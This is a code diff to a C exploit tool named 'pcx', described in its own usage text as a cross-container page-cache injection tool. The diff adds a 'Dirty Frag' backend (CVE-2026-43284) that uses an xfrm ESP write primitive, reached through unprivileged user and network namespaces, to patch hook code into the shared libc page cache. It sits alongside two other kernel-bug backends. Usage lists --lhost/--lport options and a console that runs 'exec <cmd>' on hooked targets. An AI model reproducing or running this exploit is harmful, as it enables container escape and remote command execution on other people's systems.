@@ -27,6 +27,8 @@
 #include <net/if.h>
 #include <netinet/in.h>
 #include <netinet/tcp.h>
+#include <linux/netlink.h>
+#include <sched.h>
 #include <signal.h>
 #include <stdint.h>
 #include <stdio.h>
@@ -39,9 +41,11 @@
 #include <sys/stat.h>
 #include <sys/types.h>
 #include <sys/uio.h>
+#include <sys/wait.h>
 #include <unistd.h>
 
 #include "hook_blob.h"
+#include "dirtyfrag_write4.h"
 
 #ifndef SOL_TLS
 #define SOL_TLS 282
@@ -79,7 +83,7 @@
 #define PCX_DEFAULT_MAX 254
 #define PCX_MAX_SESS 512
 
-enum { BACKEND_DW = 1, BACKEND_AFALG = 2 };
+enum { BACKEND_DW = 1, BACKEND_AFALG = 2, BACKEND_DIRTYFRAG = 3 };
 enum {
     PROLOGUE_OLD_CMPB = 0,
     PROLOGUE_GLIBC243_PUSH_RBP,
@@ -138,6 +142,7 @@ struct pcx_backup {
 static int verbose = 1;
 static int g_backend = 0;
 static char g_libc_path[PATH_MAX];
+static char g_write_path[PATH_MAX];
 static char g_backup_path[PATH_MAX] = PCX_DEFAULT_BACKUP;
 
 static void die(const char *msg) { fprintf(stderr, "[-] %s: %s\n", msg, strerror(errno)); exit(1); }
@@ -666,22 +671,89 @@ static int afalg_write(int fd, off_t file_off, const uint8_t *data, size_t len)
 /* Backend dispatch                                                    */
 /* ------------------------------------------------------------------ */
 
+/* ------------------------------------------------------------------ */
+/* Backend 3: Dirty Frag (CVE-2026-43284, xfrm ESP page-cache write)   */
+/* ------------------------------------------------------------------ */
+
+static int dirtyfrag_probe(void)
+{
+    pid_t p = fork();
+    if (p < 0)
+        return -1;
+    if (p == 0) {
+        if (unshare(CLONE_NEWUSER | CLONE_NEWNET) < 0)
+            _exit(1);
+        int sk = socket(AF_NETLINK, SOCK_RAW, NETLINK_XFRM);
+        if (sk < 0)
+            _exit(2);
+        close(sk);
+        _exit(0);
+    }
+    int st = 0;
+    if (waitpid(p, &st, 0) < 0)
+        return -1;
+    return (WIFEXITED(st) && WEXITSTATUS(st) == 0) ? 0 : -1;
+}
+
+static int dirtyfrag_write(int fd, off_t file_off, const uint8_t *data, size_t len)
+{
+    if (!g_write_path[0]) {
+        errno = ENOENT;
+        return -1;
+    }
+    off_t end = file_off + (off_t)len;
+    off_t w = file_off & ~(off_t)3;
+    size_t nwords = 0;
+    for (off_t t = w; t < end; t += 4)
+        nwords++;
+    if (nwords == 0)
+        return 0;
+    struct df_write_req *reqs = calloc(nwords, sizeof(*reqs));
+    if (!reqs)
+        return -1;
+    size_t idx = 0;
+    for (off_t t = w; t < end; t += 4) {
+        uint8_t tmp[4];
+        if (pread_full(fd, tmp, 4, t) < 0) {
+            free(reqs);
+            return -1;
+        }
+        for (int k = 0; k < 4; k++) {
+            off_t pos = t + k;
+            if (pos >= file_off && pos < end)
+                tmp[k] = data[pos - file_off];
+        }
+        /* ESP writes ESN seq_hi big-endian into the page */
+        reqs[idx].offset = t;
+        reqs[idx].value = ((uint32_t)tmp[0] << 24) | ((uint32_t)tmp[1] << 16) |
+                          ((uint32_t)tmp[2] << 8) | (uint32_t)tmp[3];
+        idx++;
+    }
+    int rc = dirtyfrag_write4_batch(g_write_path, reqs, (int)nwords);
+    free(reqs);
+    return rc;
+}
+
 static int probe_backend(int which)
 {
     if (which == BACKEND_DW) return dw_probe();
     if (which == BACKEND_AFALG) return afalg_probe();
+    if (which == BACKEND_DIRTYFRAG) return dirtyfrag_probe();
     return -1;
 }
 
 static const char *backend_name(int b)
 {
-    return b == BACKEND_DW ? "dirtywrap" : b == BACKEND_AFALG ? "afalg" : "?";
+    return b == BACKEND_DW ? "dirtywrap"
+         : b == BACKEND_AFALG ? "afalg"
+         : b == BACKEND_DIRTYFRAG ? "dirtyfrag" : "?";
 }
 
 static const char *backend_cve(int b)
 {
     return b == BACKEND_DW ? "CVE-2026-145930 (Dirty Wrap)"
-         : b == BACKEND_AFALG ? "CVE-2026-31431 (Copy Fail)" : "?";
+         : b == BACKEND_AFALG ? "CVE-2026-31431 (Copy Fail)"
+         : b == BACKEND_DIRTYFRAG ? "CVE-2026-43284 (Dirty Frag)" : "?";
 }
 
 /* ANSI colour helpers (honour NO_COLOR) */
@@ -701,8 +773,10 @@ static int choose_backend(const char *want)
 {
     if (want && strcmp(want, "dirtywrap") == 0) return dw_probe() == 0 ? BACKEND_DW : 0;
     if (want && strcmp(want, "afalg") == 0) return afalg_probe() == 0 ? BACKEND_AFALG : 0;
+    if (want && strcmp(want, "dirtyfrag") == 0) return dirtyfrag_probe() == 0 ? BACKEND_DIRTYFRAG : 0;
     if (dw_probe() == 0) return BACKEND_DW;
     if (afalg_probe() == 0) return BACKEND_AFALG;
+    if (dirtyfrag_probe() == 0) return BACKEND_DIRTYFRAG;
     return 0;
 }
 
@@ -710,6 +784,7 @@ static int backend_write(int fd, off_t off, const uint8_t *data, size_t len)
 {
     if (g_backend == BACKEND_DW) return dw_write(fd, off, data, len);
     if (g_backend == BACKEND_AFALG) return afalg_write(fd, off, data, len);
+    if (g_backend == BACKEND_DIRTYFRAG) return dirtyfrag_write(fd, off, data, len);
     return -1;
 }
 
@@ -844,6 +919,7 @@ static int do_restore(const char *libc_override, const char *want_backend, int f
         return -1;
     }
     const char *libc = libc_override && *libc_override ? libc_override : b.libc_path;
+    snprintf(g_write_path, sizeof(g_write_path), "%s", libc);
     int fd = open(libc, O_RDONLY);
     if (fd < 0) { fprintf(stderr, "[-] open %s: %s\n", libc, strerror(errno)); return -1; }
 
@@ -1201,6 +1277,12 @@ static int cmd_probe(int argc, char **argv)
     else
         printf("  %s%-10s%s %sCVE-2026-31431  (Copy Fail)%s : %sunavailable%s (algif_aead/authencesn bind failed)\n",
                C_BOLD, "afalg", C_RESET, C_CYAN, C_RESET, C_RED, C_RESET);
+    if (dirtyfrag_probe() == 0)
+        printf("  %s%-10s%s %sCVE-2026-43284  (Dirty Frag)%s : %savailable%s\n",
+               C_BOLD, "dirtyfrag", C_RESET, C_CYAN, C_RESET, C_GREEN, C_RESET);
+    else
+        printf("  %s%-10s%s %sCVE-2026-43284  (Dirty Frag)%s : %sunavailable%s (unprivileged user/net namespace blocked)\n",
+               C_BOLD, "dirtyfrag", C_RESET, C_CYAN, C_RESET, C_RED, C_RESET);
     printf("\ndry-run              : %sOK%s\n", C_GREEN, C_RESET);
     close(L.fd);
     return 0;
@@ -1225,6 +1307,7 @@ static int cmd_inject(int argc, char **argv)
     if (resolve_libc(libc_opt, g_libc_path, sizeof(g_libc_path)) < 0) return 1;
     struct layout L;
     if (discover_layout(g_libc_path, &L) < 0) return 1;
+    snprintf(g_write_path, sizeof(g_write_path), "%s", L.path);
 
     if (access(g_backup_path, F_OK) == 0) {
         fprintf(stderr, "[-] backup %s already exists; restore the previous injection first\n", g_backup_path);
@@ -1262,6 +1345,7 @@ static int cmd_inject(int argc, char **argv)
         fprintf(stderr, "[-] no usable write backend:\n");
         fprintf(stderr, "      dirtywrap  CVE-2026-145930 (Dirty Wrap) : %sunavailable%s (tls ULP not usable)\n", C_RED, C_RESET);
         fprintf(stderr, "      afalg      CVE-2026-31431  (Copy Fail) : %sunavailable%s (algif_aead/authencesn bind failed)\n", C_RED, C_RESET);
+        fprintf(stderr, "      dirtyfrag  CVE-2026-43284  (Dirty Frag) : %sunavailable%s (unprivileged user/net namespace blocked)\n", C_RED, C_RESET);
         return 1;
     }
     fprintf(stderr, "[*] libc=%s cave=%llu gate=0x%llx hook_len=%d backend=%s%s%s [%s%s%s]\n",
@@ -1323,14 +1407,15 @@ static void usage(void)
         "pcx -- cross-container page-cache injection tool\n"
         "usage:\n"
         "  pcx probe   [--libc PATH]\n"
-        "  pcx inject  [--libc PATH] [--backend auto|dirtywrap|afalg]\n"
+        "  pcx inject  [--libc PATH] [--backend auto|dirtywrap|afalg|dirtyfrag]\n"
         "              [--lhost IP] [--lport PORT] [--max N] [--backup PATH] [--quiet]\n"
-        "  pcx restore [--libc PATH] [--backend auto|dirtywrap|afalg] [--backup PATH] [--force]\n"
+        "  pcx restore [--libc PATH] [--backend auto|dirtywrap|afalg|dirtyfrag] [--backup PATH] [--force]\n"
         "\n"
         "backends:\n"
         "  dirtywrap  CVE-2026-145930 (Dirty Wrap)  kTLS splice page-cache write\n"
         "  afalg      CVE-2026-31431  (Copy Fail)   AF_ALG authencesn 4-byte write\n"
-        "  auto (default): prefer dirtywrap, fall back to afalg\n"
+        "  dirtyfrag  CVE-2026-43284  (Dirty Frag)  xfrm ESP 4-byte write (needs unprivileged userns)\n"
+        "  auto (default): dirtywrap -> afalg -> dirtyfrag\n"
         "console commands (stdin): list | target <n|all> | exec <cmd> | unhook | quit\n");
 }
 
